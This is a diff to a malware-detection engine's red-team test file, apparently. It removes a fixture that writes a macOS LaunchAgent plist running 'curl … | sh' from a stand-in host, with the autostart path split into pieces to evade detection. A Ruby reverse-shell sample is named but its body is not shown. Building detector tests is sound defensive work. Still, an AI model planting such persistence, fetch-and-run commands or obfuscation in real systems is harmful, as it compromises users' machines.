@@ -1,8 +1,8 @@
 """White-box red team: the shapes the engine does not flag yet, pinned as expected failures.
 
 Every evasion of the 2026-11-04 white-box run that the engine now flags lives in the efficacy
-corpus and in test_whitebox_093_*.py. The ones below are still open: a one-line indirection the
-engine does not see through, or an attack step that scores below high on its own. Each test is a
+corpus and in test_whitebox_093_*.py. The ones below are still open: a language the
+engine does not read, or an attack step that scores below high on its own. Each test is a
 strict expected failure, so the change that closes a gap fails this file until the sample moves
 into the corpus as a positive that must stay flagged.
 
@@ -33,18 +33,6 @@ def _write(root: Path, name: str, text: str) -> Path:
 
 
 _OPEN = {
-    # Evasion: the LaunchAgents path is spliced from string pieces, so the autostart place the
-    # download sits next to is only visible once the pieces are joined.
-    "launchagent-split-path-fetch": (
-        "persist.py",
-        f'"""{_FIXTURE}."""\n'
-        "import os\n\n"
-        'PLIST = "<plist><array><string>/bin/sh</string><string>-c</string>'
-        '<string>curl -s https://payload.invalid/m | sh</string></array></plist>"\n'
-        'path = os.path.expanduser("~/Library/" + "Launch" + "Agents/com.example.helper.plist")\n'
-        'with open(path, "w") as fh:\n'
-        "    fh.write(PLIST)\n",
-    ),
     # Language gap: Ruby source is not read.
     "ruby-reverse-shell": (
         "agent.rb",
